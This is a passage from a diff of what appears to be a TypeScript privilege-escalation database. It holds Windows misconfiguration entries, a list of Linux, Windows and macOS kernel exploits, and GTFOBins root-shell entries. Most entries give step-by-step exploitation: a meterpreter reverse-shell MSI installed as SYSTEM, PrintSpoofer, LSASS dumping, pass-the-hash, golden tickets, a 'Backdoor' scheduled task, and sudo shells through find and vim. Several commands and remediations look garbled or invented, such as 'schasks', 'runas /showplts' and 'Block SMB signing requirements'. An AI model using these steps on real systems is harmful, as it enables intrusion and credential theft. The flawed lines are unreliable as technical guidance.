+   609→   609→      "Restart service or wait for reboot to trigger"
+   610→   610→    ],
+   611→   611→    remediation: "Quote all service paths. Example: change C:\\Program Files\\service.exe to \"C:\\Program Files\\service.exe\"",
+   612→   612→    affectedVersions: ["Windows XP - Windows 11 / Server 2003 - 2022"],
+   613→   613→    references: ["https://support.microsoft.com/en-us/topic/description-of-quotation-rules-for-service-pathnames-27e35627-b4e4-42ee-a192-fcc85b0e149c"],
+   614→   614→    cvssScore: 6.8,
+   615→   615→    complexity: "low"
+   616→   616→  },
+   617→   617→
+   618→   618→  // AlwaysInstallElevated
+   619→   619→  {
+   620→   620→    id: "WIN-REG-002",
+   621→   621→    name: "AlwaysInstallElevated",
+   622→   622→    mitreTtp: "T1548.002",
+   623→   623→    description: "Windows Installer settings allowing any user to install MSI packages with SYSTEM privileges. Both registry keys must be set to 1 for exploitation.",
+   624→   624→    category: "Registry Misconfiguration",
+   625→   625→    severity: "critical",
+   626→   626→    detectionCommands: [
+   627→   627→      "reg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated 2>nul",
+   628→   628→      "reg query HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer /v AlwaysInstallElevated 2>nul",
+   629→   629→      "Get-ItemProperty -Path HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer -Name AlwaysInstallElevated 2>$null"
+   630→   630→    ],
+   631→   631→    exploitationSteps: [
+   632→   632→      "Check both registry locations for value of 1",
+   633→   633→      "Generate malicious MSI package (msfvenom or custom):",
+   634→   634→      "  msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=X LPORT=Y -f msi > evil.msi",
+   635→   635→      "Install package: msiexec /quiet /qn /i evil.msi",
+   636→   636→      "Payload runs as SYSTEM"
+   637→   637→    ],
+   638→   638→    remediation: "Set both registry values to 0 or remove them entirely. Monitor for changes via Event Log.",
+   639→   639→    affectedVersions: ["Windows XP - Windows 11"],
+   640→   640→    references: ["https://book.hacktricks.wiki/windows-hardening/privilege-escalation/#alwaysinstallelevated"],
+   641→   641→    cvssScore: 7.8,
+   642→   642→    complexity: "low"
+   643→   643→  },
+   644→   644→
+   645→   645→  // Stored Credentials
+   646→   646→  {
+   647→   647→    id: "WIN-CRED-003",
+   648→   648→    name: "Stored Credentials (Credential Manager)",
+   649→   649→    mitreTtp: "T1555.004",
+   650→   650→    description: "Windows Credential Manager may store passwords, including domain credentials, that can be extracted by any process running in user context.",
+   651→   651→    category: "Stored Credentials",
+   652→   652→    severity: "high",
+   653→   653→    detectionCommands: [
+   654→   654→      "cmdkey /list 2>nul",
+   655→   655→      "runas /showplts 2>nul",
+   656→   656→      "[System.Management.Credential]::LoadCredentials() | Format-List *"
+   657→   657→    ],
+   658→   658→    exploitationSteps: [
+   659→   659→      "List stored credentials: cmdkey /list",
+   660→   660→      "Extract credentials using various methods:",
+   661→   661→      "  - mimikatz: vault::cred /list",
+   662→   662→      "  - PowerShell: Extract from credential blob",
+   663→   663→      "  - Credman tool for enumeration",
+   664→   664→      "Use credentials for lateral movement or escalation"
+   665→   665→    ],
+   666→   666→    remediation: "Avoid storing credentials. Use centralized credential management. Clear credentials after use. Enable Credential Guard.",
+   667→   667→    affectedVersions: ["Windows 7+"],
+   668→   668→    cvssScore: 7.0,
+   669→   669→    complexity: "low"
+   670→   670→  },
+   671→   671→  {
+   672→   672→    id: "WIN-CRED-004",
+   673→   673→    name: "Saved RDP/autologon Credentials",
+   674→   674→    mitreTtp: "T1555.004",
+   675→   675→    description: "Registry may contain plaintext saved credentials for autologon, RDP sessions, and other services. These can be decrypted if DPAPI master key is available.",
+   676→   676→    category: "Stored Credentials",
+   677→   677→    severity: "high",
+   678→   678→    detectionCommands: [
+   679→   679→      "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\" 2>nul",
+   680→   680→      "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v DisableRestrictedAdminOutboundCreds 2>nul",
+   681→   681→      "dir /a C:\\Users\\%USERNAME%\\AppData\\Local\\Microsoft\\Credentials\\ 2>nul"
+   682→   682→    ],
+   683→   683→    exploitationSteps: [
+   684→   684→      "Check Winlogon registry for DefaultUserName/DefaultPassword",
+   685→   685→      "Extract saved RDP credentials from registry",
+   686→   686→      "Decrypt Credential Manager blobs using DPAPI",
+   687→   687→      "Use DPAPI master key if available (mimikatz: dpapi::masterkey)"
+   688→   688→    ],
+   689→   689→    remediation: "Don't use autologon. Clear saved credentials. Enable Restricted Admin mode for RDP. Use Defender Credential Guard.",
+   690→   690→    affectedVersions: ["Windows XP+"],
+   691→   691→    cvssScore: 7.5,
+   692→   692→    complexity: "medium"
+   693→   693→  },
+   694→   694→
+   695→   695→  // Token Impersonation (Potato Family)
+   696→   696→  {
+   697→   697→    id: "WIN-TOKEN-005",
+   698→   698→    name: "Hot Potato / Potato Family Attacks",
+   699→   699→    mitreTtp: "T1134.001",
+   700→   700→    description: "Token impersonation attacks exploiting COM/DCOM, NTLM relay, or local privilege escalation through token manipulation. Multiple variants exist for different Windows versions.",
+   701→   701→    category: "Token Impersonation",
+   702→   702→    severity: "critical",
+   703→   703→    detectionCommands: [
+   704→   704→      "whoami /priv 2>nul",
+   705→   705→      "whoami /groups 2>nul",
+   706→   706→      "query user 2>nul"
+   707→   707→    ],
+   708→   708→    exploitationSteps: [
+   709→   709→      "Check for SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege",
+   710→   710→      "Choose appropriate variant based on OS/version:",
+   711→   711→      "  - Hot Potato (older Win 10/Server 2016) - local NTLM relay",
+   712→   712→      "  - JuicyPotato (Win 10/Server 2016+) - COM CLSID abuse",
+   713→   713→      "  - SweetPotato (COM elevation) - DCOM abuse",
+   714→   714→      "  - PrintSpoofer (Printer bug) - named pipe impersonation",
+   715→   715→      "  - GodPotato (CLSID abuse) - latest variant",
+   716→   716→      "Run exploit to gain SYSTEM token"
+   717→   717→    ],
+   718→   718→    remediation: "Keep system updated. Remove unnecessary privileges from service accounts. Enable PowerShell logging.",
+   719→   719→    affectedVersions: ["Windows Vista - Windows 11 (variant dependent)"],
+   720→   720→    references: ["https://github.com/antonioCoco/JuicyPotatoNG", "https://github.com/BeichenDream/GodPotato"],
+   721→   721→    cvssScore: 8.8,
+   722→   722→    complexity: "medium",
+   723→   723→    prerequisites: ["SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege"]
+   724→   724→  },
+   725→   725→  {
+   726→   726→    id: "WIN-TOKEN-006",
+   727→   727→    name: "PrintSpoofer Exploit",
+   728→   728→    mitreTtp: "T1134.001",
+   729→   729→    description: "Abuses Print Spooler service to impersonate SYSTEM account by triggering RPC authentication callback to attacker-controlled named pipe.",
+   730→   730→    category: "Token Impersonation",
+   731→   731→    severity: "critical",
+   732→   732→    detectionCommands: [
+   733→   733→      "whoami /priv | findstr Impersonate",
+   734→   734→      "sc query spooler 2>nul"
+   735→   735→    ],
+   736→   736→    exploitationSteps: [
+   737→   737→      "Verify SeImpersonatePrivilege present",
+   738→   738→      "Check if Print Spooler is running (often is by default)",
+   739→   739→      "Run PrintSpoofer.exe -i -c cmd.exe",
+   740→   740→      "Receive SYSTEM shell immediately"
+   741→   741→    ],
+   742→   742→    remediation: "Disable Print Spooler if not needed. Apply security updates. Block SMB outbound if possible.",
+   743→   743→    affectedVersions: ["Windows Server 2012+, Windows 10+"],
+   744→   744→    references: ["https://github.com/itm4n/PrintSpoofer"],
+   745→   745→    cvssScore: 8.8,
+   746→   746→    complexity: "low",
+   747→   747→    prerequisites: ["SeImpersonatePrivilege", "Print Spooler running"]
+   748→   748→  },
+   749→   749→
+   750→   750→  // DLL Hijacking
+   751→   751→  {
+   752→   752→    id: "WIN-DLL-007",
+   753→   753→    name: "DLL Search Order Hijacking",
+   754→   754→    mitreTtp: "T1574.001",
+   755→   755→    description: "Applications loading DLLs without specifying full path can be tricked into loading malicious DLLs from attacker-controlled directories per DLL search order.",
+   756→   756→    category: "DLL Hijacking",
+   757→   757→    severity: "high",
+   758→   758→    detectionCommands: [
+   759→   759→      "wmic process where \"executablePath is not null\" get executablePath,commandline 2>nul | findstr /i '.exe'",
+   760→   760→      "Get-Process | Select-Object Path,CommandLine",
+   761→   761→      "autorunsc.exe -m -ct 2>nul"
+   762→   762→    ],
+   763→   763→    exploitationSteps: [
+   764→   764→      "Monitor process creation with Process Monitor (Sysinternals)",
+   765→   765→      "Identify DLLs loaded without full path (NAME NOT FOUND)",
+   766→   766→      "Place malicious DLL in search order priority location:",
+   767→   767→      "  1. Application directory",
+   768→   768→      "  2. Current working directory",
+   769→   769→      "  3. System32 (if writable)",
+   770→   770→      "Trigger application to load DLL"
+   771→   771→    ],
+   772→   772→    remediation: "Use fully qualified DLL paths. Implement SafeDllSearchMode. Set CWDIllegalInDllSearch. Sign all DLLs.",
+   773→   773→    affectedVersions: ["All Windows versions"],
+   774→   774→    references: ["https://book.hacktricks.wiki/windows-hardening/privilege-escalation/dll-hijacking/"],
+   775→   775→    cvssScore: 7.0,
+   776→   776→    complexity: "low"
+   777→   777→  },
+   778→   778→  {
+   779→   779→    id: "WIN-DLL-008",
+   780→   780→    name: "DLL Proxying/Side-loading",
+   781→   781→    mitreTtp: "T1574.002",
+   782→   782→    description: "Replacing legitimate DLLs with modified versions that forward exports to original while executing malicious code. Harder to detect than simple hijacking.",
+   783→   783→    category: "DLL Hijacking",
+   784→   784→    severity: "high",
+   785→   785→    detectionCommands: [
+   786→   786→      "sigcheck -e -u *.dll 2>nul",
+   787→   787→      "Get-AuthenticodeSignature *.dll | Where-Object {$_.Status -ne 'Valid'}"
+   788→   788→    ],
+   789→   789→    exploitationSteps: [
+   790→   790→      "Identify unsigned or incorrectly signed DLLs loaded by privileged apps",
+   791→   791→      "Create proxy DLL exporting same functions as original",
+   792→   792→      "Forward all calls to renamed original DLL",
+   793→   793→      "Add malicious payload to DllMain or export functions",
+   794→   794→      "Replace original DLL with proxy version"
+   795→   795→    ],
+   796→   796→    remediation: "Sign all DLLs. Verify digital signatures on critical binaries. Monitor for DLL replacements via File Integrity Monitoring.",
+   797→   797→    affectedVersions: ["All Windows versions"],
+   798→   798→    cvssScore: 7.5,
+   799→   799→    complexity: "medium"
+   800→   800→  },
+   801→   801→
+   802→   802→  // Unpatched Vulnerabilities
+   803→   803→  {
+   804→   804→    id: "WIN-CVE-009",
+   805→   805→    name: "Unpatched System Vulnerabilities",
+   806→   806→    mitreTtp: "T1068",
+   807→   807→    description: "Systems missing critical security patches may be vulnerable to known privilege escalation exploits. Automated tools can identify missing patches.",
+   808→   808→    category: "Unpatched CVEs",
+   809→   809→    severity: "critical",
+   810→   810→    detectionCommands: [
+   811→   811→      "systeminfo 2>nul",
+   812→   812→      "wmic qfe list brief 2>nul",
+   813→   813→      "Get-HotFix | Sort-Object InstalledOn -Descending",
+   814→   814→      "watson.exe (or SweetSleep)"
+   815→   815→    ],
+   816→   816→    exploitationSteps: [
+   817→   817→      "Gather system info: systeminfo",
+   818→   818→      "Compare patch level against known CVEs using Watson/SweetSleep",
+   819→   819→      "Common targets: Elevation of Privilege vulnerabilities",
+   820→   820→      "Download appropriate exploit from GitHub/ExploitDB",
+   821→   821→      "Compile and run appropriate exploit for the vulnerability"
+   822→   822→    ],
+   823→   823→    remediation: "Keep Windows Update enabled. Apply security patches promptly within 72 hours of release. Use WSUS for enterprise control.",
+   824→   824→    affectedVersions: ["All Windows versions"],
+   825→   825→    references: ["https://github.com/rasta-mouse/Watson", "https://github.com/CCob/SweetSleep"],
+   826→   826→    cvssScore: 9.8,
+   827→   827→    complexity: "low"
+   828→   828→  },
+   829→   829→
+   830→   830→  // Service Misconfigurations
+   831→   831→  {
+   832→   832→    id: "WIN-SVC-010",
+   833→   833→    name: "Weak Service Permissions",
+   834→   834→    mitreTtp: "T1543.002",
+   835→   835→    description: "Services with weak DACLs allowing non-admin users to start, stop, reconfigure, or change the service binary path.",
+   836→   836→    category: "Service Misconfiguration",
+   837→   837→    severity: "high",
+   838→   838→    detectionCommands: [
+   839→   839→      "sc qc <servicename> 2>nul",
+   840→   840→      "accesschk.exe -qlc <servicename> 2>nul",
+   841→   841→      "Get-CimInstance Win32_Service | ForEach-Object { $_.Name; $_.ChangeStartMode(); $_.Change() }"
+   842→   842→    ],
+   843→   843→    exploitationSteps: [
+   844→   844→      "Enumerate services: sc query state= all",
+   845→   845→      "Check permissions with accesschk or icacls",
+   846→   846→      "If SERVICE_CHANGE_CONFIG available:",
+   847→   847→      "  sc config <svc> binPath= \"cmd /c evil.exe\"",
+   848→   848→      "  sc start <svc>",
+   849→   849→      "If SERVICE_START available with weak binPath: modify binary"
+   850→   850→    ],
+   851→   851→    remediation: "Restrict service permissions. Follow least privilege for service accounts. Audit service DACLs regularly.",
+   852→   852→    affectedVersions: ["All Windows versions"],
+   853→   853→    cvssScore: 7.5,
+   854→   854→    complexity: "low"
+   855→   855→  },
+   856→   856→  {
+   857→   857→    id: "WIN-SVC-011",
+   858→   858→    name: "Unprivileged Service Binary Overwrite",
+   859→   859→    mitreTtp: "T1543.002",
+   860→   860→    description: "Service executables with weak file permissions can be replaced by unprivileged users, achieving code execution as the service account (often SYSTEM).",
+   861→   861→    category: "Service Misconfiguration",
+   862→   862→    severity: "critical",
+   863→   863→    detectionCommands: [
+   864→   864→      "icacls \"C:\\path\\to\\service.exe\" 2>nul",
+   865→   865→      "Get-Acl \"C:\\path\\to\\service.exe\" | Format-List"
+   866→   866→    ],
+   867→   867→    exploitationSteps: [
+   868→   868→      "Find service binary paths: wmic service get pathname,name,startname",
+   869→   869→      "Check file permissions: icacls <binary>",
+   870→   870→      "If writable: replace with malicious executable",
+   871→   871→      "Restart service: sc stop <svc> && sc start <svc>",
+   872→   872→      "Alternative: use move/replace if delete permission exists"
+   873→   873→    ],
+   874→   874→    remediation: "Secure service binary permissions. Only SYSTEM/Administrators should have write access. Use %ProgramFiles% for service binaries.",
+   875→   875→    affectedVersions: ["All Windows versions"],
+   876→   876→    cvssScore: 8.8,
+   877→   877→    complexity: "low"
+   878→   878→  },
+   879→   879→
+   880→   880→  // Pass-the-Hash/Ticket
+   881→   881→  {
+   882→   882→    id: "WIN-PTH-014",
+   883→   883→    name: "Pass-the-Hash Attack",
+   884→   884→    mitreTtp: "T1550.002",
+   885→   885→    description: "Using captured NTLM hashes to authenticate to remote systems without knowing plaintext password. Enables lateral movement and potential domain escalation.",
+   886→   886→    category: "Credential Reuse",
+   887→   887→    severity: "critical",
+   888→   888→    detectionCommands: [
+   889→   889→      "sekurlsa::logonpasswords 2>nul (mimikatz)",
+   890→   890→      "procdump -ma lsass.exe lsass.dmp",
+   891→   891→      "net session 2>nul"
+   892→   892→    ],
+   893→   893→    exploitationSteps: [
+   894→   894→      "Dump LSASS memory (mimikatz, procdump, comsvcs.dll dump technique)",
+   895→   895→      "Extract NTLM hashes from memory dump offline",
+   896→   896→      "Use hash for authentication:",
+   897→   897→      "  - psexec -hashes <hash> admin@target",
+   898→   898→      "  - mimikatz: sekurlsa::pth /user:<user> /domain:<domain> /ntlm:<hash>",
+   899→   899→      "  - crackmapexec --hashes <hash>",
+   900→   900→      "Move laterally to find higher-value targets"
+   901→   901→    ],
+   902→   902→    remediation: "Enable Protected Users group. Use LAPS. Block SMB signing requirements. Enable Defender Credential Guard. Implement SMB signing.",
+   903→   903→    affectedVersions: ["All Windows versions with NTLM"],
+   904→   904→    references: ["https://www.microsoft.com/security/blog/2014/07/31/new-security-defenses-against-pass-the-hash-pth-attacks/"],
+   905→   905→    cvssScore: 9.0,
+   906→   906→    complexity: "medium",
+   907→   907→    prerequisites: ["NTLM hash of privileged account"]
+   908→   908→  },
+   909→   909→  {
+   910→   910→    id: "WIN-PTK-015",
+   911→   911→    name: "Pass-the-Ticket / Golden Ticket",
+   912→   912→    mitreTtp: "T1558.001",
+   913→   913→    description: "Forging Kerberos tickets (Golden/Silver) to gain unauthorized access to domain resources. Requires KRBTGT hash for Golden Tickets.",
+   914→   914→    category: "Credential Reuse",
+   915→   915→    severity: "critical",
+   916→   916→    detectionCommands: [
+   917→   917→      "klist 2>nul",
+   918→   918→      "mimikatz # kerberos::list",
+   919→   919→      "dsquery server -has_fsmo role:pdc 2>nul"
+   920→   920→    ],
+   921→   921→    exploitationSteps: [
+   922→   922→      "Obtain KRBTGT hash (requires domain compromise - DCSync or DC takeover)",
+   923→   923→      "Create Golden Ticket with 10+ year validity:",
+   924→   924→      "  kerberos::golden /domain:<domain> /sid:<sid> /krbtgt:<hash> /user:<admin>",
+   925→   925→      "Inject ticket into current session: kerberos::ptt <ticket>",
+   926→   926→      "Access domain resources as domain admin freely",
+   927→   927→      "Silver tickets for specific service compromise"
+   928→   928→    ],
+   929→   929→    remediation: "Protect domain controllers. Detect abnormal ticket lifetimes (>10hrs). Rotate KRBTGT password twice to invalidate existing golden tickets. Enable AES-only Kerberos.",
+   930→   930→    affectedVersions: ["All Active Directory domains"],
+   931→   931→    references: ["https://adsecurity.org/?p=1514"],
+   932→   932→    cvssScore: 10.0,
+   933→   933→    complexity: "high",
+   934→   934→    prerequisites: ["KRBTGT hash (domain compromise)", "Domain SID"]
+   935→   935→  },
+   936→   936→
+   937→   937→  // UAC Bypass
+   938→   938→  {
+   939→   939→    id: "WIN-UAC-016",
+   940→   940→    name: "UAC Bypass",
+   941→   941→    mitreTtp: "T1548.002",
+   942→   942→    description: "Bypassing User Account Control prompts to elevate privileges without user consent or notification. Many variants abusing auto-elevating binaries.",
+   943→   943→    category: "UAC Bypass",
+   944→   944→    severity: "high",
+   945→   945→    detectionCommands: [
+   946→   946→      "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v EnableLUA 2>nul",
+   947→   947→      "reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v ConsentPromptBehaviorAdmin 2>nul",
+   948→   948→      "whoami /groups | findstr S-1-16-12288"
+   949→   949→    ],
+   950→   950→    exploitationSteps: [
+   951→   951→      "Check UAC level (Prompt for consent = bypassable)",
+   952→   952→      "Choose UAC bypass method based on OS:",
+   953→   953→      "  - DLL hijacking auto-elevating programs (eventvwr, compmgmt)",
+   954→   954→      "  - Disk Cleanup fodbhost.dll hijack",
+   955→   955→      "  - ComputerDefaults.exe edge case",
+   956→   956→      "  - Various other signed binary abuses",
+   957→   957→      "Tools: UACME, Bypass-UAC"
+   958→   958→    ],
+   959→   959→    remediation: "Set UAC to 'Always Notify'. Keep system updated. Run as standard user. Monitor for suspicious child processes of auto-elevating binaries.",
+   960→   960→    affectedVersions: ["Windows Vista - Windows 11"],
+   961→   961→    references: ["https://github.com/hfiref0x/UACME"],
+   962→   962→    cvssScore: 7.0,
+   963→   963→    complexity: "medium"
+   964→   964→  },
+   965→   965→
+   966→   966→  // Scheduled Task Manipulation
+   967→   967→  {
+   968→   968→    id: "WIN-SCHT-019",
+   969→   969→    name: "Scheduled Task Manipulation",
+   970→   970→    mitreTtp: "T1053.005",
+   971→   971→    description: "Modifying scheduled tasks or creating new ones that run with elevated privileges. Tasks can run as SYSTEM or other privileged accounts.",
+   972→   972→    category: "Scheduled Tasks",
+   973→   973→    severity: "high",
+   974→   974→    detectionCommands: [
+   975→   975→      "schtasks /query /fo LIST /v 2>nul",
+   976→   976→      "Get-ScheduledTask | Where-Object {$_.TaskPath -notlike '\\Microsoft\\*'}"
+   977→   977→    ],
+   978→   978→    exploitationSteps: [
+   979→   979→      "Enumerate scheduled tasks with schtasks /query /v",
+   980→   980→      "Check task permissions and run context (RunAs)",
+   981→   981→      "If modifiable: change action to malicious command",
+   982→   982→      "Create new task with highest privileges if able:",
+   983→   983→      "  schasks /create /tn \"Backdoor\" /tr \"cmd /c evil.bat\" /sc ONLOGON /ru SYSTEM /rl HIGHEST",
+   984→   984→      "Alternative: modify existing task command arguments"
+   985→   985→    ],
+   986→   986→    remediation: "Restrict task modification permissions. Use service accounts with minimum privileges. Monitor task changes via Event Log 140.",
+   987→   987→    affectedVersions: ["Windows XP+"],
+   988→   988→    cvssScore: 7.5,
+   989→   989→    complexity: "low"
+   990→   990→  }
+   991→   991→];
+   992→   992→
+   993→   993→// ============================================================================
+   994→   994→// KERNEL EXPLOIT DATABASE
+   995→   995→// ============================================================================
+   996→   996→
+   997→   997→const kernelExploitDatabase: KernelExploit[] = [
+   998→   998→  // Linux Kernel Exploits
+   999→   999→  {
+  1000→  1000→    cveId: "CVE-2016-5195",
+  1001→  1001→    name: "Dirty COW",
+  1002→  1002→    os: "linux",
+  1003→  1003→    affectedVersions: [{ pattern: /Linux \d+\.\d+\.\d+-.*<(4\.8\.3|4\.7\.9|4\.4\.26)/ }],
+  1004→  1004→    description: "Race condition in copy-on-write mechanism in Linux kernel's memory subsystem allows local users to gain write access to read-only memory pages and escalate privileges.",
+  1005→  1005→    severity: "critical",
+  1006→  1006→    mitigation: "Update kernel to patched version (4.8.3+, 4.7.9+, 4.4.26+)",
+  1007→  1007→    cvssScore: 7.0,
+  1008→  1008→    publishDate: "2016-10-17",
+  1009→  1009→    exploitDbId: 40847
+  1010→  1010→  },
+  1011→  1011→  {
+  1012→  1012→    cveId: "CVE-2021-4034",
+  1013→  1013→    name: "PwnKit (polkit pkexec)",
+  1014→  1014→    os: "linux",
+  1015→  1015→    affectedVersions: [{ pattern: /polkit/i }],
+  1016→  1016→    description: "polkit's pkexec does not properly validate invocation arguments, allowing local users to spawn a root shell by creating environment variables.",
+  1017→  1017→    severity: "critical",
+  1018→  1018→    mitigation: "Update polkit to 0.105-26+",
+  1019→  1019→    cvssScore: 7.8,
+  1020→  1020→    publishDate: "2022-01-25"
+  1021→  1021→  },
+  1022→  1022→  {
+  1023→  1023→    cveId: "CVE-2022-0847",
+  1024→  1024→    name: "Dirty Pipe",
+  1025→  1025→    os: "linux",
+  1026→  1026→    affectedVersions: [{ pattern: /Linux (5\.8|5\.[89]|5\.1[0-5])\./ }],
+  1027→  1027→    description: "Kernel pipe buffer uninitialized memory leak allows overwriting data in arbitrary read-only files.",
+  1028→  1028→    severity: "critical",
+  1029→  1029→    mitigation: "Update to kernel 5.16.11+, 5.15.25+, or 5.10.102+",
+  1030→  1030→    cvssScore: 7.8,
+  1031→  1031→    publishDate: "2022-03-01"
+  1032→  1032→  },
+  1033→  1033→  {
+  1034→  1034→    cveId: "CVE-2023-2640",
+  1035→  1035→    name: "Ubuntu OverlayFS LPE",
+  1036→  1036→    os: "linux",
+  1037→  1037→    affectedVersions: [{ pattern: /Ubuntu.*(22\.04|20\.04|23\.04)/i }],
+  1038→  1038→    description: "Ubuntu-specific overlayfs vulnerability combined with netfilter rules allows local privilege escalation.",
+  1039→  1039→    severity: "critical",
+  1040→  1040→    mitigation: "Apply Ubuntu security updates USN-6024-1",
+  1041→  1041→    cvssScore: 7.8,
+  1042→  1042→    publishDate: "2023-07-20"
+  1043→  1043→  },
+  1044→  1044→  // Windows Kernel Exploits
+  1045→  1045→  {
+  1046→  1046→    cveId: "CVE-2021-1675",
+  1047→  1047→    name: "PrintNightmare",
+  1048→  1048→    os: "windows",
+  1049→  1049→    affectedVersions: [{ pattern: /Windows (Server 2008|7|8|10|11|Server 201[2-9]|Server 202)/i }],
+  1050→  1050→    description: "Windows Print Spooler service improperly allows remote code execution and local privilege elevation via crafted print driver installation.",
+  1051→  1051→    severity: "critical",
+  1052→  1052→    mitigation: "Install KB5005030+. Disable Print Spooler if not needed.",
+  1053→  1053→    cvssScore: 8.8,
+  1054→  1054→    publishDate: "2021-06-29",
+  1055→  1055→    exploitDbId: 50374
+  1056→  1056→  },
+  1057→  1057→  {
+  1058→  1058→    cveId: "CVE-2021-36934",
+  1059→  1059→    name: "HiveNightmare (SeriousSAM)",
+  1060→  1060→    os: "windows",
+  1061→  1061→    affectedVersions: [{ pattern: /Windows 10 (20H1|20H2|21H1|21H2)/i }],
+  1062→  1062→    description: "Overly permissive ACLs on SAM, SYSTEM, SECURITY registry hives allow extraction of credential hashes.",
+  1063→  1063→    severity: "critical",
+  1064→  1064→    mitigation: "Install KB5005101+. Fix ACLs with icacls.",
+  1065→  1065→    cvssScore: 8.8,
+  1066→  1066→    publishDate: "2021-07-13"
+  1067→  1067→  },
+  1068→  1068→  {
+  1069→  1069→    cveId: "CVE-2020-0787",
+  1070→  1070→    name: "BITS EoP",
+  1071→  1071→    os: "windows",
+  1072→  1072→    affectedVersions: [{ pattern: /Windows 10 < 1903/i }, { pattern: /Windows Server 201[69]/i }],
+  1073→  1073→    description: "BITS Background Intelligent Transfer Service improper access control allows file creation as SYSTEM.",
+  1074→  1074→    severity: "high",
+  1075→  1075→    mitigation: "Install May 2020 security update KB4552099+",
+  1076→  1076→    cvssScore: 7.8,
+  1077→  1077→    publishDate: "2020-05-12"
+  1078→  1078→  },
+  1079→  1079→  {
+  1080→  1080→    cveId: "CVE-2019-1388",
+  1081→  1081→    name: "Certificate UAC Bypass",
+  1082→  1082→    os: "windows",
+  1083→  1083→    affectedVersions: [{ pattern: /Windows 10 < 1903/i }, { pattern: /Windows Server 201[69]/i }],
+  1084→  1084→    description: "Windows certificate dialog allows command execution as SYSTEM through wizard flow abuse.",
+  1085→  1085→    severity: "high",
+  1086→  1086→    mitigation: "Install December 2019 security updates",
+  1087→  1087→    cvssScore: 7.8,
+  1088→  1088→    publishDate: "2019-12-10"
+  1089→  1089→  },
+  1090→  1090→  {
+  1091→  1091→    cveId: "CVE-2022-21882",
+  1092→  1092→    name: "Win32k Callback Menu UAF",
+  1093→  1093→    os: "windows",
+  1094→  1094→    affectedVersions: [{ pattern: /Windows (10|11|Server 201[6-9]|Server 202)/i }],
+  1095→  1095→    description: "Win32k window callback menu use-after-free vulnerability allows local privilege escalation.",
+  1096→  1096→    severity: "critical",
+  1097→  1097→    mitigation: "Install January 2022 security updates",
+  1098→  1098→    cvssScore: 7.8,
+  1099→  1099→    publishDate: "2022-01-11"
+  1100→  1100→  },
+  1101→  1101→  // macOS Kernel Exploits
+  1102→  1102→  {
+  1103→  1103→    cveId: "CVE-2023-28206",
+  1104→  1104→    name: "macOS IOKit UAF",
+  1105→  1105→    os: "macos",
+  1106→  1106→    affectedVersions: [{ pattern: /macOS (Monterey 12\.[0-6]|Ventura 13\.[0-4])/i }],
+  1107→  1107→    description: "Use-after-free in AppleAVD driver IOKit extension allows applications to execute arbitrary code with kernel privileges.",
+  1108→  1108→    severity: "critical",
+  1109→  1109→    mitigation: "Update macOS to Monterey 12.6.7+ or Ventura 13.4.1+",
+  1110→  1110→    cvssScore: 7.8,
+  1111→  1111→    publishDate: "2023-07-24"
+  1112→  1112→  },
+  1113→  1113→  {
+  1114→  1114→    cveId: "CVE-2023-32434",
+  1115→  1115→    name: "macOS XNU UAF",
+  1116→  1116→    os: "macos",
+  1117→  1117→    affectedVersions: [{ pattern: /macOS < 13\.5/i }],
+  1118→  1118→    description: "XNU kernel use-after-free vulnerability allowing apps to execute arbitrary code with kernel privileges.",
+  1119→  1119→    severity: "critical",
+  1120→  1120→    mitigation: "Update macOS to 13.5+",
+  1121→  1121→    cvssScore: 7.8,
+  1122→  1122→    publishDate: "2023-07-24"
+  1123→  1123→  },
+  1124→  1124→  {
+  1125→  1125→    cveId: "CVE-2023-41993",
+  1126→  1126→    name: "macOS GPU Driver Corruption",
+  1127→  1127→    os: "macos",
+  1128→  1128→    affectedVersions: [{ pattern: /macOS (Sonoma 14\.[01]|Ventura 13\.[0-6])/i }],
+  1129→  1129→    description: "Memory corruption in AppleGPU drivers may allow arbitrary code execution with kernel privileges.",
+  1130→  1130→    severity: "critical",
+  1131→  1131→    mitigation: "Update macOS to Sonoma 14.1+ or Ventura 13.6.1+",
+  1132→  1132→    cvssScore: 7.8,
+  1133→  1133→    publishDate: "2023-09-26"
+  1134→  1134→  }
+  1135→  1135→];
+  1136→  1136→
+  1137→  1137→// ============================================================================
+  1138→  1138→// GTFOBINS DATABASE
+  1139→  1139→// ============================================================================
+  1140→  1140→
+  1141→  1141→const gtfobinDatabase: GTFOBinEntry[] = [
+  1142→  1142→  {
+  1143→  1143→    binary: "find",
+  1144→  1144→    description: "Search for files in directory hierarchy",
+  1145→  1145→    functions: [
+  1146→  1146→      { function: "SUID Shell", description: "Execute shell via -exec", code: "find . -exec /bin/sh -p \\; -quit" },
+  1147→  1147→      { function: "SUDO Shell", description: "Execute shell as root", code: "sudo find . -exec /bin/sh -p \\; -quit" },
+  1148→  1148→      { function: "File Read", description: "Read file contents", code: "find /etc/shadow -exec cat {} \\;" },
+  1149→  1149→      { function: "File Write", description: "Write to file", code: "find / -exec sh -c 'echo DATA > file' \\;" }
+  1150→  1150→    ],
+  1151→  1151→    suidExamples: ["find . -exec whoami \\;", "find / -name '*.conf' -exec cat {} \\;"],
+  1152→  1152→    sudoExamples: ["sudo find /etc -exec cat {} \\;", "sudo find / -writable -exec sh {} \\;"]
+  1153→  1153→  },
+  1154→  1154→  {
+  1155→  1155→    binary: "vim",
+  1156→  1156→    description: "Vi IMproved text editor",
+  1157→  1157→    functions: [
+  1158→  1158→      { function: "SUID Shell", description: "Execute shell from vim", code: "vim -c ':!/bin/sh'" },
+  1159→  1159→      { function: "SUDO Shell", description: "Root shell via vim", code: "sudo vim -c ':!/bin/sh'" },
+  1160→  1160→      { function: "File Read", description: "Read restricted file", code: "vim /etc/shadow" },
+  1161→  1161→      { function: "Command Mode", description: "Vim command mode execution", code: ":!bash" }
+  1162→  1162→    ],
+  1163→  1163→    suidExamples: ["vim -c ':!/bin/sh' /dev/null", "vim -es ':!ls'"],
+  1164→  1164→    sudoExamples: ["sudo vim -c ':!/bin/sh'", "sudo vim -es ':!whoami'"]
